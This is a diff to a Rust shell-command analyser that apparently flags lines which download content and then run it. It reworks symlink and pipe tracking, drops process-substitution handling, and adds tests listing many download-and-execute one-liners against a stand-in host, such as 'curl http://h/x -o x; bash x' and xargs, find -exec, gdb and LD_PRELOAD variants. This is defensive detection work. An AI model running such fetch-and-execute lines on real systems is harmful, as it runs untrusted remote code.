@@ -53,14 +53,11 @@ const MAX_LOOKS: usize = 256;
 /// downloaded text.
 const MAX_TEXT: usize = 1 << 20;
 
-/// Process substitutions followed in one line.
-const MAX_FEEDS: usize = 16;
-
 /// Directories put on `$PATH`, and files named for programs to load. With
 /// more, a line that downloads anything counts as running it.
 const MAX_DIRS: usize = 64;
 
-/// Links followed in a row.
+/// Names of one file, through the links of the line.
 const MAX_LINKS: usize = 8;
 
 /// Downloaders whose saved files [`fetcher_outputs`] knows.
@@ -225,19 +222,22 @@ impl Fetched {
     /// line, and those on disk.
     fn spellings(&self, path: &Path) -> Vec<PathBuf> {
         let mut out = vec![path.to_path_buf()];
-        let mut next = 0;
-        while next < out.len() && out.len() <= MAX_LINKS {
-            let from = out[next].clone();
-            for link in from.ancestors().filter(|_| !self.links.is_empty()) {
+        let mut todo = if self.links.is_empty() {
+            Vec::new()
+        } else {
+            out.clone()
+        };
+        while let Some(from) = todo.pop() {
+            for link in from.ancestors() {
                 let rest = from.strip_prefix(link).unwrap_or(link);
                 for file in self.links.get(link).into_iter().flatten() {
-                    let target = file.components().chain(rest.components()).collect();
-                    if out.len() <= MAX_LINKS && !out.contains(&target) {
-                        out.push(target);
+                    let target: PathBuf = file.components().chain(rest.components()).collect();
+                    if out.len() < MAX_LINKS && !out.contains(&target) {
+                        out.push(target.clone());
+                        todo.push(target);
                     }
                 }
             }
-            next += 1;
         }
         if self.looks.get() < MAX_LOOKS {
             self.looks.set(self.looks.get() + 1);
@@ -336,10 +336,11 @@ impl Fetched {
         if self.in_tree(dir) {
             return vec![dir.path.join(ANY_NAME)];
         }
+        let is_pattern = has_wildcard(&dir.path);
         let covers = |path: &Path| {
             dir.loose
                 || path.starts_with(&dir.path)
-                || (has_wildcard(&dir.path) && path_glob_matches(&dir.path, path, true))
+                || (is_pattern && path_glob_matches(&dir.path, path, true))
         };
         let trees = self.trees.iter().filter(|tree| covers(tree));
         self.files
@@ -368,7 +369,6 @@ struct Pipe {
 /// A group being read.
 #[derive(Default)]
 struct Level {
-    kind: Option<Opened>,
     /// What the group reads.
     input: bool,
     /// Downloaded text was printed since the group began.
@@ -398,7 +398,6 @@ struct Tracker {
     outer: Vec<Level>,
     /// Spent from [`MAX_TEXT`].
     text: Cell<usize>,
-    feeds: usize,
     /// Commands built for what a `find` or `xargs` is given, now being read.
     depth: usize,
     repeats: bool,
@@ -425,12 +424,11 @@ impl Tracker {
         let traps = kind == Opened::Code && self.pipe.traps;
         self.repeats |= traps || matches!(kind, Opened::Loop | Opened::Function);
         let input = if kind == Opened::Code {
-            self.pipe.input || self.pipe.redirected || self.pipe.carries
+            self.pipe.carries
         } else {
             self.next_input()
         };
         let level = Level {
-            kind: Some(kind),
             input,
             elsewhere: self.level.elsewhere || traps || kind == Opened::Function,
             ..Level::default()
@@ -444,13 +442,10 @@ impl Tracker {
         };
         let group = std::mem::replace(&mut self.level, outer);
         self.level.runs_input |= group.runs_input;
-        // The pipeline that carries the code was seen to print it already.
-        if group.kind != Some(Opened::Code) {
-            self.level.piped = false;
-            self.level.last = group.prints;
-            self.level.prints |= group.prints;
-            self.level.last_runs_input = group.runs_input;
-        }
+        self.level.piped = false;
+        self.level.last = group.prints;
+        self.level.prints |= group.prints;
+        self.level.last_runs_input = group.runs_input;
     }
 
     const fn next_input(&self) -> bool {
@@ -491,13 +486,13 @@ impl Tracker {
             self.pipe.carries = self.level.last;
             self.found |= self.pipe.redirected && self.level.last_runs_input;
         } else {
-            let last = self.pipe.carries || self.pipe.input || self.pipe.redirected;
+            let last = self.pipe.carries;
             self.level.last = last || (pipeline.again && self.level.last);
             self.level.prints |= last;
             self.level.piped = false;
             self.level.last_runs_input = false;
         }
-        if !(self.pipe.carries || self.pipe.input || self.pipe.redirected) {
+        if !(self.pipe.carries || self.pipe.redirected) {
             return;
         }
         self.pipe.carries = true;
@@ -506,7 +501,6 @@ impl Tracker {
                 op,
                 RedirectOp::Stdout | RedirectOp::StdoutAppend | RedirectOp::Merge
             ) {
-                self.feed_substitution(target, pipeline.places);
                 let target = mark_unread(target, pipeline.placeholders);
                 self.add(&target, pipeline.places, false);
             }
@@ -541,10 +535,7 @@ impl Tracker {
         self.pass_on(command);
         if fed || reads {
             self.pipe.carries = true;
-            self.derive(argv, places, reads);
-            for arg in &argv.args {
-                self.feed_substitution(arg, places);
-            }
+            self.derive(argv, places);
         }
         self.link(argv, places);
         if self.save(argv, places) {
@@ -554,7 +545,7 @@ impl Tracker {
 
     /// Where `word` leads from each of `places`.
     fn locate(&self, word: &str, places: &[Place]) -> Vec<Spot> {
-        if word.is_empty() || word == "-" {
+        if word.is_empty() {
             return Vec::new();
         }
         // The directory `cd` gives the same command.
@@ -656,14 +647,11 @@ impl Tracker {
 
     fn names_fetched(&self, argv: &Argv, places: &[Place]) -> bool {
         // `cp FILE DEST` reads only the first.
-        let operands: Vec<&str> = argv
+        let dest = argv
             .positional()
             .filter(|word| !is_unexpanded_brace_word(word))
-            .collect();
-        let dest = operands
             .last()
-            .copied()
-            .filter(|_| operands.len() > 1 && is_copier(tool_name(argv)))
+            .filter(|_| is_copier(tool_name(argv)))
             .filter(|_| option_value(argv, &["-t", "--target-directory"]).is_none());
         !self.fetched.is_empty()
             && argv
@@ -932,26 +920,26 @@ impl Tracker {
     }
 
     /// Remember what `argv` makes of the downloaded files or text it reads.
-    fn derive(&mut self, argv: &Argv, places: &[Place], reads: bool) {
-        let head = tool_name(argv);
+    fn derive(&mut self, argv: &Argv, places: &[Place]) {
+        let outputs = if tool_name(argv) == "ln" {
+            Vec::new()
+        } else {
+            derived_outputs(argv)
+        };
         // A directory among the sources is copied with all it holds.
-        let sources: Vec<&str> = argv.positional().collect();
-        let whole = is_copier(head)
-            && reads
-            && sources
-                .iter()
+        let whole = outputs.iter().any(|(_, tree)| !tree)
+            && argv
+                .positional()
                 .flat_map(|word| self.locate(word, places))
                 .any(|spot| {
                     self.fetched.in_tree(&spot)
                         || (!self.fetched.holds_file(&spot)
                             && !self.fetched.below(&spot).is_empty())
                 });
-        if head != "ln" {
-            for (path, tree) in derived_outputs(argv) {
-                self.add(&path, places, tree);
-                if whole && !tree {
-                    self.add(&path, places, true);
-                }
+        for (path, tree) in outputs {
+            self.add(&path, places, tree);
+            if whole && !tree {
+                self.add(&path, places, true);
             }
         }
         for (path, tree) in written_files(argv) {
@@ -1014,32 +1002,6 @@ impl Tracker {
             }
         }
         true
-    }
-
-    /// `tee >(cat > FILE)`, given downloaded text.
-    fn feed_substitution(&mut self, word: &str, places: &[Place]) {
-        if !word.starts_with(">(") {
-            return;
-        }
-        self.feeds += 1;
-        if self.feeds > MAX_FEEDS {
-            self.fetched.full = true;
-            return;
-        }
-        let expansion = Cell::new(EXPANSION_BYTES);
-        for body in word_substitutions(word) {
-            let bash = parse_inner_code(&body, Budget::new(&expansion));
-            let pipe = std::mem::take(&mut self.pipe);
-            let input = std::mem::replace(&mut self.level.input, true);
-            let piped = std::mem::replace(&mut self.level.piped, false);
-            self.depth += 1;
-            let start = places.first().and_then(|place| place.cwd.clone());
-            walk_groups(&body, &bash, start, &mut |visit| self.visit(visit));
-            self.depth -= 1;
-            self.level.piped = piped;
-            self.level.input = input;
-            self.pipe = pipe;
-        }
     }
 }
 
@@ -1551,6 +1513,28 @@ mod tests {
         "curl 'http://h/{a,b}/{c,d}' -o '#2-#1.sh'; bash d-a.sh",
         "curl http://h/x -o x.cpio; cpio -idm < x.cpio; ./x",
         "curl http://h/x -o x.cpio; pax -rf x.cpio; ./x",
+        "f() { { bash x.sh; }; }; curl http://h/x -o /tmp/x.sh; cd /tmp; f",
+        "trap 'bash x.sh' EXIT; curl http://h/x -o /tmp/x.sh; cd /tmp",
+        "curl http://h/x -o x; { { bash; }; } < x",
+        "for d in a b; do { curl http://h/x; } | tee $d; done; bash b",
+        "for d in x y; do cat $d | { cat > z; }; done; curl http://h/x -o x; bash z",
+        "curl http://h/x -o x; { cat; } < x > y; bash y",
+        "curl http://h/x -o x; { python3; } < x",
+        r#"X_Y=$(curl http://h/x); echo "$X_Y" > y; bash y"#,
+        r#"curl http://h/x -o x; echo "$(< x)" > y; bash y"#,
+        "curl http://h/x -o x; ls | xargs bash",
+        r"curl http://h/x -o x; find . -exec cat {} \; ; find . -exec cat {} \; ; find . -exec cat {} \; ; find . -name x -exec bash {} \;",
+        "curl http://h/x -o x; vim -es -S x",
+        "curl http://h/x -o x; gdb -batch -x x",
+        "curl http://h/x -o x; /lib/ld-musl-x86_64.so.1 ./x",
+        "curl http://h/x -o a.jar; jar --extract --file a.jar; ./x",
+        "curl http://h/x -o x; find . -exec cat {} + -exec bash {} +",
+        "curl http://h/x -o x.rb; ruby -rset x.rb",
+        "curl http://h/x -o code.rb; ruby -r./code.rb y.rb",
+        "git clone http://h/r; cp r/x /usr/local/bin/x; x",
+        "for d in a b; do { curl http://h/x; } | env -C $d tee x; done; bash b/x",
+        "curl http://h/x -o x; ls | xargs cat; ls | xargs cat; ls | xargs cat; ls | xargs bash",
+        "{ { curl http://h/x; }; echo ok; } > y; bash y",
     ];
 
     const HARMLESS: &[&str] = &[
@@ -1642,6 +1626,33 @@ mod tests {
         "curl http://h/x -o x.json; python3 -m y x.json",
         "curl 'http://h/f[1-9].txt' -o '#1.txt'; bash x.sh",
         "curl http://h/Makefile -o d/Makefile; make -C e",
+        "curl http://h/x -o d/x.sh; bash *.sh",
+        "curl http://h/x -o x; cd /; bash -c ./x",
+        "curl http://h/x -o x; bash -c 'cd /; ./x'",
+        "curl http://h/x -o x; { bash; } < y",
+        "curl http://h/x -o x; cp x y d; bash y",
+        "curl http://h/x; echo ok | { cat > y; }; bash y",
+        "curl http://h/x -o x; cat < x; bash",
+        "curl http://h/x | tar xz; awk -f - y",
+        "X=$(curl http://h/v); echo ok > y; bash y",
+        "curl http://h/x -o d/x; cp y d; bash d/y",
+        "curl http://h/x -o d/x; cp {y,d}; bash d/y",
+        "curl http://h/x -o x; uv run x",
+        "curl http://h/x -o /opt/x/y; PATH=/opt/x:$PATH; ./y",
+        "curl http://h/x -o x; ln -s y bin/y; y",
+        "curl http://h/x -o x.vsix; code x.vsix",
+        "curl http://h/x -o x; date | xargs bash",
+        "curl http://h/x -o x; cp x d; bash d/y",
+        "curl http://h/x -o x.pkg; pacman -Qp x.pkg",
+        "curl http://h/x -o x.py; python3 -c 'print(1)' -m x",
+        "curl http://h/x -o x.go; go vet x.go; ./x",
+        "curl http://h/x -o x.zip; python3 -m y x.zip; ./z",
+        "curl http://h/x -o x.zip; python3 y.py x.zip; ./z",
+        "curl http://h/x -o a.jar; jar --list --file a.jar; ./y",
+        r"curl http://h/x -o X.SH; find . -iname y -exec bash {} \;",
+        "curl http://h/x -o d.json; ruby -e1 d.json",
+        "curl http://h/x -o d.csv; perl -pe's/a/b/' d.csv",
+        r"curl http://h/x -o x; find /y* -exec bash {} \;",
     ];
 
     #[track_caller]
@@ -1658,19 +1669,132 @@ mod tests {
         check(RUNS, true);
     }
 
+    fn spot(path: &str) -> Spot {
+        Spot {
+            path: path.into(),
+            loose: false,
+            anywhere: false,
+        }
+    }
+
+    #[test]
+    fn names_are_followed_through_links() {
+        let mut fetched = Fetched::default();
+        for i in 0..MAX_LINKS {
+            fetched.link(format!("/l{i}").into(), format!("/l{}", i + 1).into());
+        }
+        fetched.link("/l1".into(), "/l0".into());
+        assert_eq!(fetched.spellings(Path::new("/l6/x")).len(), 3);
+        assert_eq!(fetched.spellings(Path::new("/l0")).len(), MAX_LINKS);
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn links_on_disk_are_followed_up_to_the_limit() {
+        let dir = tempfile::tempdir().expect("tempdir");
+        let dir = dir.path().canonicalize().expect("canonical");
+        std::fs::create_dir(dir.join("d")).expect("dir");
+        std::os::unix::fs::symlink(dir.join("d"), dir.join("l")).expect("link");
+        let fetched = Fetched::default();
+        for _ in 0..MAX_LOOKS {
+            let names = fetched.spellings(&dir.join("l/x"));
+            assert_eq!(names, [dir.join("l/x"), dir.join("d/x")]);
+        }
+        assert_eq!(fetched.spellings(&dir.join("l/x")), [dir.join("l/x")]);
+    }
+
+    #[test]
+    fn too_many_names_count_as_all() {
+        for (files, trees, links) in [(1, 0, 0), (0, 1, 0), (0, 0, 1), (1, 1, 0), (0, 1, 1)] {
+            let mut fetched = Fetched::default();
+            let each = MAX_FILES / (files + trees + links);
+            for i in 0..each * files {
+                fetched.files.insert(format!("/f{i}").into());
+            }
+            for i in 0..each * trees {
+                fetched.trees.insert(format!("/t{i}").into());
+            }
+            for i in 0..each * links {
+                fetched.link(format!("/a{i}").into(), "/b".into());
+            }
+            assert!(!fetched.holds(&spot("/y")));
+            fetched.add(&spot("/x"), false);
+            assert!(fetched.holds(&spot("/y")), "{files} {trees} {links}");
+        }
+    }
+
     #[test]
     fn counts_as_run_beyond_the_limits() {
-        let dirs: Vec<String> = (0..=MAX_DIRS).map(|i| format!("/p{i}")).collect();
-        let dirs = dirs.join(":");
-        for variable in ["PATH", "LD_PRELOAD"] {
-            let line = format!("curl http://h/x -o x; export {variable}={dirs}; y");
-            check(&[&line], true);
-            check(&[&line.replace("curl", "echo")], false);
+        // `LD_PRELOAD` is also taken as one name.
+        for (variable, most) in [("PATH", MAX_DIRS), ("LD_PRELOAD", MAX_DIRS - 1)] {
+            for count in [most, most + 1] {
+                let dirs: Vec<String> = (0..count).map(|i| format!("/p{i}")).collect();
+                let set = format!("export {variable}={}", dirs.join(":"));
+                check(&[&format!("curl http://h/x -o x; {set}; y")], count > most);
+                check(
+                    &[&format!("{set}; curl http://h/x -o x; ./y")],
+                    count > most,
+                );
+                check(&[&format!("echo http://h/x -o x; {set}; y")], false);
+            }
         }
-        check(
-            &[&format!("export PATH={dirs}; curl http://h/x -o x; ./y")],
-            true,
-        );
+    }
+
+    #[test]
+    fn unread_parts_of_a_name_are_wildcards() {
+        for (name, folded) in [
+            ("a.sh", "a.sh"),
+            ("run-$X_1.sh", "run-*.sh"),
+            ("run-${X}1.sh", "run-*1.sh"),
+            ("run-$(date +%s)1.sh", "run-*1.sh"),
+            ("run-`date`1.sh", "run-*1.sh"),
+            ("$", "*"),
+        ] {
+            let folded = Path::new("d").join(folded.replace('*', &UNREAD.to_string()));
+            assert_eq!(
+                fold_unread_name(&Path::new("d").join(name)),
+                folded,
+                "{name}"
+            );
+        }
+    }
+
+    #[test]
+    fn substitutions_read_only_what_feeds_them() {
+        let mut tracker = Tracker::default();
+        tracker.fetched.add(&spot("/x"), false);
+        let here = [Place::new(None, false)];
+        for (word, expected) in [
+            ("$(cat < /x)", true),
+            ("$(cat < /z)", false),
+            ("$(date > /x)", false),
+        ] {
+            assert_eq!(tracker.is_fetched_text(word, &here), expected, "{word}");
+        }
+    }
+
+    #[test]
+    fn variables_are_read_by_their_whole_name() {
+        let mut tracker = Tracker::default();
+        tracker.variables.insert("X_1".to_owned());
+        for (word, expected) in [
+            ("a${X_1}b", true),
+            ("$X_1/b", true),
+            ("$X", false),
+            ("$X_12", false),
+            ("X_1", false),
+        ] {
+            assert_eq!(tracker.is_fetched_text(word, &[]), expected, "{word}");
+        }
+    }
+
+    #[test]
+    fn long_substitutions_count_as_downloaded_text() {
+        let tracker = Tracker::default();
+        let word = "$(date)";
+        tracker.text.set(MAX_TEXT - word.len());
+        assert!(!tracker.is_fetched_text(word, &[]));
+        assert!(tracker.is_fetched_text(word, &[]));
     }
 
     #[test]
